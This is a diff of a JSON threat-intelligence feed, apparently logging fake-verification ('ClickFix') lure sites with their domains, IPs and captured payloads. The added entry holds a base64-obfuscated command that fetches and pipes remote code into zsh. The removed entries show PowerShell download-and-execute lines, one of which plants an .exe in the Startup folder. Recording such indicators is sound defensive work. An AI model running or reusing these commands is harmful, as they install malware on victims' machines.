@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "zee.ph",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "77.37.83.97"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29945228",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_391b=e6ade7;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9mZTk4MjU2ZWZhMzhiYjE0MGU4OTRmMzQ2NzQzZDVkNzUyZGJlYzZiMTQ4YThkMTg3MDA1ZjlkYTU5ODg2NTkwJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxed1c1h055q0omll511xmk2",
+    "ScannedAt": "2026-12-08T07:10:50.754000+00:00"
+  },
+  {
     "UrlDomain": "evergreenhomes.in",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -8622,54 +8642,5 @@
     ],
     "ReportId": "cmx2zgs2t0w230omlo6lvut9c",
     "ScannedAt": "2026-11-30T08:05:28.797000+00:00"
-  },
-  {
-    "UrlDomain": "chijandel.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "193.141.3.65"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/bc6e196329ca2253",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933711",
-        "Type": "Reference"
-      },
-      {
-        "Value": "ex",
-        "Type": "Hostname"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/bc6e196329ca2253'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/bc6e196329ca2253"
-    ],
-    "ReportId": "cmx2xlgo90vre0omluqsq4zx7",
-    "ScannedAt": "2026-11-30T07:13:08.024000+00:00"
-  },
-  {
-    "UrlDomain": "berkeley-robotics-report.pages.dev",
-    "DeliveryUrl": [
-      "nzf.pages.dev"
-    ],
-    "PayloadUrl": [
-      "https://nzf.pages.dev/l.exe"
-    ],
-    "IP": [
-      "172.66.44.194"
-    ],
-    "Related": [],
-    "Payload": "powershell -NoExit -Command \"Invoke-WebRequest 'https://nzf[.]pages[.]dev/l.exe' -OutFile (Join-Path $env:APPDATA 'Microsoft/Windows/Start Menu/Programs/Startup/iwin.exe');Restart-Computer;Write-Host ''\"",
-    "ResolvedDownloadUrl": [
-      "https://nzf.pages.dev/l.exe"
-    ],
-    "ReportId": "cmx2x88n00vor0omlqb3alvqx",
-    "ScannedAt": "2026-11-30T07:02:51.147000+00:00"
   }
 ]
